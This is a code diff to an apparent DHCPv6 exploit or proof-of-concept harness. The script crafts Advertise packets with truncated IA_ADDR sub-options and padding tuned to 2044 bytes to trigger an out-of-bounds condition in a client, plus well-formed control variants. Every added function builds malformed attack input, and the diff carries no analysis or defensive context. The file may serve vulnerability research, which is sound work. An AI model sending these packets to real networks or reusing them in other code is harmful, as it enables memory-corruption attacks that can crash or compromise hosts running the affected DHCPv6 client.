@@ -77,7 +77,7 @@ def _wf_2044(txid, cid, iaid, addr16):
 
 
 def _oob(txid, cid, iaid, addr8=b'\x20\x01\x0d\xb8\x9f\x9f\x41\xff',
-         pre=b'', post=b'', full_iaddr=False, top_2044=False):
+         pre=b'', post=b'', full_iaddr=False, pad_type=0xFFFF):
     """OOB Advertise. addr8 = first 8 bytes of the 16-byte IA_ADDR address."""
     cid_opt = dhcp6_option(OPT_CLIENTID, cid)
     sid_opt = dhcp6_option(OPT_SERVERID, server_duid())
@@ -87,7 +87,7 @@ def _oob(txid, cid, iaid, addr8=b'\x20\x01\x0d\xb8\x9f\x9f\x41\xff',
     pad_data = max(2044 - non_pad, 0)
     pad = bytes(range(256)) * (pad_data // 256) + bytes(range(pad_data % 256))
     ia_data = iaid + struct.pack('>II', 3600, 5400)
-    ia_data += struct.pack('>HH', 0xFFFF, pad_data) + pad
+    ia_data += struct.pack('>HH', pad_type, pad_data) + pad
     ia_data += struct.pack('>HH', OPT_IA_ADDR, 24) + addr8
     if full_iaddr:
         ia_data += b'\x9f\x41\xff\x9f\x41\xff\x9f\x41'
@@ -96,23 +96,79 @@ def _oob(txid, cid, iaid, addr8=b'\x20\x01\x0d\xb8\x9f\x9f\x41\xff',
     return dhcp6_msg(DHCP6_ADVERTISE, txid, pkt)
 
 
+def _wf_innerpad(txid, cid, iaid, pad_len=None, total=None):
+    """Well-formed Advertise with a 0xFFFF pad sub-option inside IA_NA."""
+    cid_opt = dhcp6_option(OPT_CLIENTID, cid)
+    sid_opt = dhcp6_option(OPT_SERVERID, server_duid())
+    st, dn = _status_opt(), _dns_opt()
+
+    def build(plen):
+        pad = bytes(range(256)) * (plen // 256) + bytes(range(plen % 256))
+        d = iaid + struct.pack('>II', 1800, 2880)
+        d += struct.pack('>HH', 0xFFFF, plen) + pad
+        d += dhcp6_option(OPT_IA_ADDR, RA_ADDR + struct.pack('>II', 3600, 7200))
+        opts = cid_opt + sid_opt + dhcp6_option(OPT_IA_NA, d) + st + dn
+        return dhcp6_msg(DHCP6_ADVERTISE, txid, opts)
+
+    if total is not None:
+        pad_len = total - len(build(0))
+    return build(max(pad_len, 0))
+
+
+def _oob_small(txid, cid, iaid, pad_len=60):
+    """OOB Advertise (truncated IA_ADDR) but small total size (~200B)."""
+    cid_opt = dhcp6_option(OPT_CLIENTID, cid)
+    sid_opt = dhcp6_option(OPT_SERVERID, server_duid())
+    pre = _status_opt() + _dns_opt()
+    pad = bytes(range(256)) * (pad_len // 256) + bytes(range(pad_len % 256))
+    ia = iaid + struct.pack('>II', 3600, 5400)
+    ia += struct.pack('>HH', 0xFFFF, pad_len) + pad
+    ia += struct.pack('>HH', OPT_IA_ADDR, 24) + b'\x20\x01\x0d\x20\x00\x00\x00\x00'
+    return dhcp6_msg(DHCP6_ADVERTISE, txid,
+                     cid_opt + sid_opt + pre + dhcp6_option(OPT_IA_NA, ia))
+
+
+def _oob_multi_iaddr(txid, cid, iaid):
+    """OOB Advertise padded with repeated *valid* IA_ADDR sub-options."""
+    cid_opt = dhcp6_option(OPT_CLIENTID, cid)
+    sid_opt = dhcp6_option(OPT_SERVERID, server_duid())
+    pre = _status_opt() + _dns_opt()
+    full = dhcp6_option(OPT_IA_ADDR, RA_ADDR + struct.pack('>II', 3600, 7200))
+    tail = struct.pack('>HH', OPT_IA_ADDR, 24) + b'\x20\x01\x0d\x20\x00\x00\x00\x00'
+    base = 4 + len(cid_opt) + len(sid_opt) + len(pre) + 4 + 12 + len(tail)
+    rem = 2044 - base
+    k, left = divmod(rem, len(full))
+    if left and left < 4:
+        k -= 1
+        left += len(full)
+    body = full * k
+    if left:
+        body += dhcp6_option(0x7FFC, b'\x00' * (left - 4))
+    ia = iaid + struct.pack('>II', 3600, 5400) + body + tail
+    pkt = dhcp6_msg(DHCP6_ADVERTISE, txid,
+                    cid_opt + sid_opt + pre + dhcp6_option(OPT_IA_NA, ia))
+    assert len(pkt) == 2044, len(pkt)
+    return pkt
+
+
 RA_ADDR = socket.inet_pton(socket.AF_INET6, '2001:0d20::34')
 DB8_ADDR = socket.inet_pton(socket.AF_INET6, '2001:db8::34')
+RA_PFX8 = b'\x20\x01\x0d\x20\x00\x00\x00\x00'
 
 VARIANTS = [
-    ('oob-raprefix',     lambda t, c, i: _oob(t, c, i, b'\x20\x01\x0d\x20\x00\x00\x00\x00')),
-    ('oob-dns-before-ra', lambda t, c, i: _oob(t, c, i, b'\x20\x01\x0d\x20\x00\x00\x00\x00',
-                                               pre=_status_opt() + _dns_opt())),
-    ('oob-stock',        lambda t, c, i: _oob(t, c, i)),
-    ('oob-dns-before-db8', lambda t, c, i: _oob(t, c, i,
-                                                pre=_status_opt() + _dns_opt())),
-    ('oob-dns-after',    lambda t, c, i: _oob(t, c, i,
-                                              post=_status_opt() + _dns_opt())),
-    ('oob-full-iaddr',   lambda t, c, i: _oob(t, c, i, full_iaddr=True)),
-    ('wf-ra-dns',        lambda t, c, i: _wf(t, c, i, RA_ADDR, True)),
-    ('wf-ra-nodns',      lambda t, c, i: _wf(t, c, i, RA_ADDR, False)),
-    ('wf-db8-dns',       lambda t, c, i: _wf(t, c, i, DB8_ADDR, True)),
-    ('wf-2044-toppad',   lambda t, c, i: _wf_2044(t, c, i, RA_ADDR)),
+    ('wf-2044-toppad',    lambda t, c, i: _wf_2044(t, c, i, RA_ADDR)),
+    ('wf-innerpad-s',     lambda t, c, i: _wf_innerpad(t, c, i, pad_len=40)),
+    ('wf-innerpad-2044',  lambda t, c, i: _wf_innerpad(t, c, i, total=2044)),
+    ('oob-small-ra',      lambda t, c, i: _oob_small(t, c, i)),
+    ('oob-multi-iaddr',   lambda t, c, i: _oob_multi_iaddr(t, c, i)),
+    ('oob-statuspad',     lambda t, c, i: _oob(t, c, i, RA_PFX8,
+                                               pre=_status_opt() + _dns_opt(),
+                                               pad_type=0x000D)),
+    ('oob-7ffc-pad',      lambda t, c, i: _oob(t, c, i, RA_PFX8,
+                                               pre=_status_opt() + _dns_opt(),
+                                               pad_type=0x7FFC)),
+    ('oob-raprefix',      lambda t, c, i: _oob(t, c, i, RA_PFX8)),
+    ('wf-ra-dns',         lambda t, c, i: _wf(t, c, i, RA_ADDR, True)),
 ]
 
 
